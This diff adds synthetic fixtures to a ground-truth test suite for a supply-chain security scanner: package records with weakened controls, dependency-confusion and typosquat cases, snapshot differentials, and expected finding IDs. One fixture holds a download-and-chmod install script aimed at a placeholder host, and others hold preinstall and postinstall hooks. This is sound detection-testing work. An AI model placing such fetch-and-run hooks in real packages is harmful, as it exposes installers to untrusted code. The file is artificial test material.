@@ -13852,6 +13852,469 @@ TRAPS.extend([
 ])
 
 
+# ------------------------------------------------------- Wave 30 D4 push
+# supply_chain was the nineteenth lane to D4 (17 planted; SBOM,
+# offline CVE/KEV, reachability and provenance already present,
+# but no cross-package graph, snapshot differential or own
+# floating-version/public-registry/weak-hash/install-script/
+# privileged-publish intel).  This block plants the new offline
+# corpus-discovery organ (package/registry/build-artifact/SBOM
+# snapshots + download/install/publish aggregates, real base
+# analyzer per export) and the snapshot differential.
+# Fixture values differ from unit tests.
+# supply_chain 17 -> 104 planted (+87), traps 2 -> 12.
+
+
+def _w30_discovery(corpus, events=()):
+    from app.supply_chain import discover_supply_corpus
+    return lambda: discover_supply_corpus(
+        corpus, events=list(events))[0]
+
+
+def _w30_diff(baseline, current):
+    from app.supply_chain import analyze_supply_differential
+    return lambda: analyze_supply_differential(
+        baseline, current)[0]
+
+
+def _w30_exp(cid):
+    return ExpectedIssue(cid, check_ids=(cid,),
+                         tier_ceiling="observed")
+
+
+_W30_FP = "fp-harbor-supply-" + "7a" * 16
+_W30_POLICY = "policy-harbor-" + "8b" * 16
+
+
+def _w30_package(name, **over):
+    package = {
+        "package": name, "package_id": f"hb-{name}",
+        "ecosystem": "pypi", "version": "4.5.6",
+        "environment": "standard", "criticality": "standard",
+        "status": "active", "owner": "harbor-supply",
+        "owner_status": "active", "enabled": True,
+        "attestation_enforced": True,
+        "signature_verification_enabled": True,
+        "hash_verification_enabled": True,
+        "namespace_isolation_enabled": True,
+        "trusted_publishing_enforced": True,
+        "install_scripts_disabled": True,
+        "sbom_generation_enabled": True,
+        "provenance_retention_days": 730,
+        "signing_key_age_days": 20, "publisher_count": 3,
+        "support_status": "supported",
+        "last_review_days_ago": 45, "last_activity_days_ago": 0,
+        "hash_algorithm": "sha256",
+        "registry_url": "https://packages.example.invalid/",
+        "signing_fingerprints": [f"fp-hb-{name}-" + "34" * 8],
+    }
+    package.update(over)
+    return package
+
+
+def _w30_bad_corpus():
+    prod = {"environment": "production"}
+    unpinned_export = {"package.json":
+                       '{"name":"hb-unpinned","version":"1.0.0",'
+                       '"dependencies":{"lodash":"^4.17.21"}}'}
+    packages = [
+        _w30_package("hb-attest", provenance_required=False,
+                     **prod),
+        _w30_package("hb-sig", signature_required=False, **prod),
+        _w30_package("hb-hash", integrity_required=False, **prod),
+        _w30_package("hb-ns",
+                     dependency_confusion_protection_enabled=False,
+                     **prod),
+        _w30_package("hb-trusted",
+                     oidc_publishing_enforced=False, **prod),
+        _w30_package("hb-script-policy",
+                     ignore_scripts_enforced=False, **prod),
+        _w30_package("hb-sbom", sbom_required=False, **prod),
+        _w30_package("hb-retention", sbom_retention_days=30,
+                     **prod),
+        _w30_package("hb-stale-key", publish_token_age_days=200,
+                     **prod),
+        _w30_package("hb-publishers", maintainer_count=18,
+                     **prod),
+        _w30_package("hb-unpinned", export=unpinned_export,
+                     **prod),
+        _w30_package("hb-confusion", internal=True,
+                     registry_url="https://pypi.org/", **prod),
+        _w30_package("hb-weak", checksum_algorithm="crc32",
+                     **prod),
+        _w30_package("hb-script", install_scripts=[
+            "wget https://example.invalid/x && chmod +x x"],
+            **prod),
+        _w30_package("hb-vuln", components=[
+            {"name": "hb-comp", "version": "1.0.0",
+             "vuln_ids": ["VULN-HB-1"]}], **prod),
+        _w30_package("hb-eol", criticality="critical",
+                     support_days_remaining=-60),
+        _w30_package("hb-cred-prod",
+                     signing_fingerprints=[_W30_FP], **prod),
+        _w30_package("hb-cred-lab", environment="staging",
+                     signing_fingerprints=[_W30_FP]),
+        _w30_package("hb-policy-a",
+                     recipe_fingerprints=[_W30_POLICY], **prod),
+        _w30_package("hb-policy-b",
+                     recipe_fingerprints=[_W30_POLICY]),
+        _w30_package("hb-ownerless", owner="", **prod),
+        _w30_package("hb-terminated", owner_status="departed"),
+        _w30_package("hb-retired", status="retired",
+                     enabled=True),
+        _w30_package("hb-dup-a", package_id="hb-duplicate"),
+        _w30_package("hb-dup-b", package_id="hb-duplicate"),
+        _w30_package("hb-stale", criticality="high",
+                     last_access_review_days_ago=640),
+        _w30_package("hb-silent", criticality="critical",
+                     silent_days=30),
+    ]
+    for i in range(4):
+        packages.append(_w30_package(
+            f"hb-drift-{i}", posture_policy="harbor-supply",
+            signature_verification_enabled=(i != 0)))
+    events = [
+        {"package": "hb-ghost", "status": "recorded",
+         "kind": "download"},
+        {"package": "hb-attest", "status": "success",
+         "action": "npm publish"},
+    ]
+    return packages, events
+
+
+_W30_DISCOVERY = (
+    "attestation_enforcement_disabled_prod_package",
+    "signature_verification_disabled_prod_package",
+    "hash_integrity_enforcement_disabled_prod_package",
+    "namespace_isolation_disabled_prod_package",
+    "trusted_publishing_enforcement_disabled_prod_package",
+    "install_script_policy_disabled_prod_package",
+    "sbom_generation_disabled_prod_package",
+    "short_provenance_retention_prod_package",
+    "stale_signing_credential_prod_package",
+    "publisher_sprawl_prod_package",
+    "unpinned_version_indicator_prod_package",
+    "dependency_confusion_indicator_prod_package",
+    "weak_integrity_indicator_prod_package",
+    "install_script_indicator_prod_package",
+    "vulnerable_component_indicator_prod_package",
+    "support_eol_critical_package",
+    "signing_fingerprint_shared_across_packages",
+    "signing_fingerprint_shared_prod_nonprod",
+    "build_policy_fingerprint_shared_across_packages",
+    "policy_drift_outlier", "ownerless_prod_package",
+    "terminated_owner_active_package",
+    "decommissioned_package_still_enabled",
+    "duplicate_package_identity",
+    "stale_review_critical_package",
+    "silent_critical_package", "activity_unknown_package",
+    "activity_privileged_publish_aggregate",
+)
+
+
+def _w30_variant_corpus():
+    prod = {"environment": "prod"}
+    packages = [
+        _w30_package("hv-attest", attestation_disabled=True,
+                     **prod),
+        _w30_package("hv-sig",
+                     unsigned_artifacts_allowed=True, **prod),
+        _w30_package("hv-hash", integrity_not_required=True,
+                     **prod),
+        _w30_package("hv-ns", namespace_isolation_disabled=True,
+                     **prod),
+        _w30_package("hv-trusted",
+                     long_lived_publish_tokens_allowed=True,
+                     **prod),
+        _w30_package("hv-script-policy",
+                     install_scripts_allowed=True, **prod),
+        _w30_package("hv-sbom", sbom_not_required=True, **prod),
+        _w30_package("hv-retention", retention_days=10, **prod),
+        _w30_package("hv-key", key_age_days=180, **prod),
+        _w30_package("hv-publishers", publisher_count=40, **prod),
+        _w30_package("hv-unpinned", version="latest", **prod),
+        _w30_package("hv-confusion", typosquat_of="requests",
+                     **prod),
+        _w30_package("hv-weak", integrity_present=False, **prod),
+        _w30_package("hv-script",
+                     install_script="python -c pass", **prod),
+        _w30_package("hv-eol", criticality="critical",
+                     support_status="yanked"),
+        _w30_package("hv-ownerless", owner="", **prod),
+        _w30_package("hv-stale", criticality="critical",
+                     review_days_ago=900),
+    ]
+    events = [
+        {"package": "hv-shadow", "status": "success",
+         "kind": "install"},
+        {"package": "hv-attest", "status": "success",
+         "kind": "privileged_publish"},
+    ]
+    return packages, events
+
+
+_W30_VARIANT = (
+    "attestation_enforcement_disabled_prod_package",
+    "signature_verification_disabled_prod_package",
+    "hash_integrity_enforcement_disabled_prod_package",
+    "namespace_isolation_disabled_prod_package",
+    "trusted_publishing_enforcement_disabled_prod_package",
+    "install_script_policy_disabled_prod_package",
+    "sbom_generation_disabled_prod_package",
+    "short_provenance_retention_prod_package",
+    "stale_signing_credential_prod_package",
+    "publisher_sprawl_prod_package",
+    "unpinned_version_indicator_prod_package",
+    "dependency_confusion_indicator_prod_package",
+    "weak_integrity_indicator_prod_package",
+    "install_script_indicator_prod_package",
+    "support_eol_critical_package", "ownerless_prod_package",
+    "stale_review_critical_package",
+    "activity_unknown_package",
+    "activity_privileged_publish_aggregate",
+)
+
+
+def _w30_diff_pair():
+    baseline_packages = [
+        _w30_package("hb-controls", environment="production"),
+        _w30_package("hb-cred-a",
+                     signing_fingerprints=["fp-a-" + "78" * 8]),
+        _w30_package("hb-cred-b",
+                     signing_fingerprints=["fp-b-" + "9a" * 8]),
+        _w30_package("hb-owner"),
+        _w30_package("hb-retired", status="archived",
+                     enabled=False),
+        _w30_package("hb-review", last_review_days_ago=180),
+    ]
+    baseline = {"packages": baseline_packages,
+                "activity_aggregates": [{
+                    "package": "hb-controls",
+                    "status": "success", "kind": "download"}]}
+    current = {
+        "packages": [dict(p) for p in baseline_packages],
+        "activity_aggregates": list(baseline["activity_aggregates"])}
+    by_name = {p["package"]: p for p in current["packages"]}
+    by_name["hb-controls"].update(
+        attestation_enforced=False,
+        signature_verification_enabled=False,
+        hash_verification_enabled=False,
+        namespace_isolation_enabled=False,
+        trusted_publishing_enforced=False,
+        install_scripts_disabled=False,
+        sbom_generation_enabled=False,
+        provenance_retention_days=3, signing_key_age_days=400,
+        publisher_count=25, version_spec=">=1.0",
+        public_registry_overlap=True, hash_algorithm="md5",
+        install_script_indicator=True,
+        support_status="deprecated")
+    by_name["hb-cred-a"]["signing_fingerprints"] = [_W30_FP]
+    by_name["hb-cred-b"]["signing_fingerprints"] = [_W30_FP]
+    by_name["hb-owner"]["owner_status"] = "terminated"
+    by_name["hb-retired"]["enabled"] = True
+    by_name["hb-review"]["last_review_days_ago"] = 800
+    current["activity_aggregates"].append(
+        {"package": "hb-shadow", "status": "success",
+         "kind": "download"})
+    return baseline, current
+
+
+_W30_DIFF = (
+    "attestation_enforcement_disabled",
+    "signature_verification_disabled",
+    "hash_integrity_enforcement_disabled",
+    "namespace_isolation_disabled",
+    "trusted_publishing_enforcement_disabled",
+    "install_script_policy_disabled",
+    "sbom_generation_disabled",
+    "retention_crossed_threshold",
+    "signing_credential_age_crossed_threshold",
+    "publisher_count_crossed_threshold",
+    "unpinned_version_indicator_appeared",
+    "dependency_confusion_indicator_appeared",
+    "weak_integrity_indicator_appeared",
+    "install_script_indicator_appeared",
+    "support_ended",
+    "signing_fingerprint_newly_shared",
+    "package_became_ownerless_or_terminated",
+    "decommissioned_package_newly_enabled",
+    "review_staleness_crossed_threshold",
+    "new_shadow_activity_source",
+)
+
+
+def _w30_diff_variant():
+    baseline_packages = [
+        _w30_package("hv-controls", environment="prod"),
+        _w30_package("hv-cred-a",
+                     signing_fingerprints=["fp-a-" + "bc" * 8]),
+        _w30_package("hv-cred-b",
+                     signing_fingerprints=["fp-b-" + "de" * 8]),
+        _w30_package("hv-owner"),
+        _w30_package("hv-retired", status="decommissioned",
+                     enabled=False),
+        _w30_package("hv-review", last_review_days_ago=300),
+    ]
+    baseline = {"packages": baseline_packages,
+                "activity_aggregates": []}
+    current = {"packages": [dict(p) for p in baseline_packages],
+               "activity_aggregates": [
+                   {"package": "hv-ghost", "status": "recorded",
+                    "kind": "install"}]}
+    by_name = {p["package"]: p for p in current["packages"]}
+    by_name["hv-controls"].update(
+        provenance_disabled=True,
+        signature_verification_disabled=True,
+        hash_verification_disabled=True,
+        registry_isolation_disabled=True,
+        trusted_publishing_disabled=True,
+        install_script_policy_disabled=True,
+        sbom_generation_disabled=True,
+        artifact_retention_days=45,
+        publish_token_age_days=120, maintainer_count=15,
+        version_spec="^4.5.6", typosquat_of="lodash",
+        checksum_present=False,
+        scripts={"preinstall": "bash setup.sh"},
+        deprecated=True)
+    by_name["hv-cred-a"]["signing_fingerprints"] = [_W30_FP]
+    by_name["hv-cred-b"]["signing_fingerprints"] = [_W30_FP]
+    by_name["hv-owner"]["owner"] = ""
+    by_name["hv-retired"]["enabled"] = True
+    by_name["hv-review"]["last_review_days_ago"] = 500
+    return baseline, current
+
+
+PLANTED.extend([
+    PlantedCase("supply_chain", "wave30-discovery-corpus",
+                _w30_discovery(*_w30_bad_corpus()),
+                tuple(_w30_exp("supply_chain.discovery." + name)
+                      for name in _W30_DISCOVERY)),
+    PlantedCase("supply_chain", "wave30-discovery-variant",
+                _w30_discovery(*_w30_variant_corpus()),
+                tuple(_w30_exp("supply_chain.discovery." + name)
+                      for name in _W30_VARIANT)),
+    PlantedCase("supply_chain", "wave30-differential-regressions",
+                _w30_diff(*_w30_diff_pair()),
+                tuple(_w30_exp("supply_chain.diff." + name)
+                      for name in _W30_DIFF)),
+    PlantedCase("supply_chain", "wave30-differential-variant",
+                _w30_diff(*_w30_diff_variant()),
+                tuple(_w30_exp("supply_chain.diff." + name)
+                      for name in _W30_DIFF)),
+])
+
+CLEAN.extend([
+    CleanCase("supply_chain", "wave30-discovery-clean-corpus",
+              _w30_discovery(
+                  [_w30_package(f"hb-clean-{i}",
+                                environment="production"
+                                if i == 0 else "standard",
+                                criticality="critical"
+                                if i == 1 else "standard")
+                   for i in range(4)],
+                  events=[{"package": "hb-clean-0",
+                           "status": "success",
+                           "kind": "download"}])),
+    CleanCase("supply_chain", "wave30-differential-identical",
+              _w30_diff(_w30_diff_pair()[0], _w30_diff_pair()[0])),
+])
+
+TRAPS.extend([
+    TrapCase("supply_chain", "wave30-nonprod-decommissioned-scoped",
+             _w30_discovery([
+                 _w30_package("hb-trap-dev", environment="dev",
+                              attestation_enforced=False,
+                              signature_verification_enabled=False,
+                              owner="",
+                              sbom_generation_enabled=False,
+                              provenance_retention_days=1),
+                 _w30_package("hb-trap-retired",
+                              status="decommissioned",
+                              enabled=False,
+                              owner_status="terminated")]),
+             "non-prod/decommissioned posture is out of prod scope"),
+    TrapCase("supply_chain", "wave30-failed-and-known-package-activity",
+             _w30_discovery(
+                 [_w30_package("hb-trap-main",
+                               environment="production")],
+                 events=[
+                     {"package": "hb-trap-ghost",
+                      "status": "failed", "action": "publish"},
+                     {"package": "mirror-harbor",
+                      "status": "success", "kind": "download"},
+                     {"package": "hb-trap-main",
+                      "status": "denied",
+                      "action": "add_maintainer"}]),
+             "failed/denied activity and known packages are not "
+             "shadow"),
+    TrapCase("supply_chain", "wave30-partial-export-no-absence",
+             _w30_discovery([
+                 {"package": "hb-trap-partial",
+                  "environment": "production"}]),
+             "omitted fields invent no absence findings"),
+    TrapCase("supply_chain", "wave30-differential-improvement",
+             _w30_diff(_w30_diff_pair()[1], _w30_diff_pair()[0]),
+             "improvements are not regressions"),
+    TrapCase("supply_chain", "wave30-policy-split-not-outlier",
+             _w30_discovery([
+                 _w30_package(f"hb-split-{i}",
+                              policy_group="harbor-split",
+                              attestation_enforced=(i >= 2))
+                 for i in range(4)]),
+             "a 2/2 policy split has no single drift outlier"),
+    TrapCase("supply_chain", "wave30-same-package-fingerprints",
+             _w30_discovery([
+                 _w30_package("hb-solo", environment="production",
+                              signing_fingerprints=[_W30_FP,
+                                                    _W30_FP],
+                              build_policy_fingerprints=[
+                                  _W30_POLICY, _W30_POLICY])]),
+             "one package holding its own fingerprints is not "
+             "sharing"),
+    TrapCase("supply_chain", "wave30-thresholds-at-boundary",
+             _w30_discovery([
+                 _w30_package("hb-boundary",
+                              environment="production",
+                              criticality="critical",
+                              provenance_retention_days=90,
+                              signing_key_age_days=90,
+                              publisher_count=10,
+                              last_review_days_ago=365,
+                              last_activity_days_ago=14)]),
+             "values exactly at threshold are not breaches"),
+    TrapCase("supply_chain", "wave30-nonprod-policy-fingerprint",
+             _w30_discovery([
+                 _w30_package("hb-policy-lab-a",
+                              environment="lab",
+                              build_policy_fingerprints=[
+                                  _W30_POLICY]),
+                 _w30_package("hb-policy-lab-b",
+                              environment="dev",
+                              build_policy_fingerprints=[
+                                  _W30_POLICY])]),
+             "build-policy fingerprints shared only outside prod "
+             "are not flagged"),
+    TrapCase("supply_chain", "wave30-exact-popular-private-registry",
+             _w30_discovery([
+                 _w30_package("requests",
+                              environment="production",
+                              private=True,
+                              scripts={
+                                  "postinstall": "node build.js"})]),
+             "exact popular name on a private registry with a "
+             "benign build script is not confusion/script risk"),
+    TrapCase("supply_chain", "wave30-deprecated-noncritical-scoped",
+             _w30_discovery([
+                 _w30_package("hb-trap-deprecated",
+                              support_status="deprecated"),
+                 _w30_package("hb-trap-yanked",
+                              environment="lab",
+                              support_status="yanked")]),
+             "deprecated/yanked outside critical scope is not "
+             "flagged"),
+])
+
+
 def run_groundtruth(include_traps: bool = True) -> Dict[str, ModuleScore]:
     """Measure detection + false positives for every specialist module."""
     scores: Dict[str, ModuleScore] = {m: ModuleScore(m) for m in MODULES}
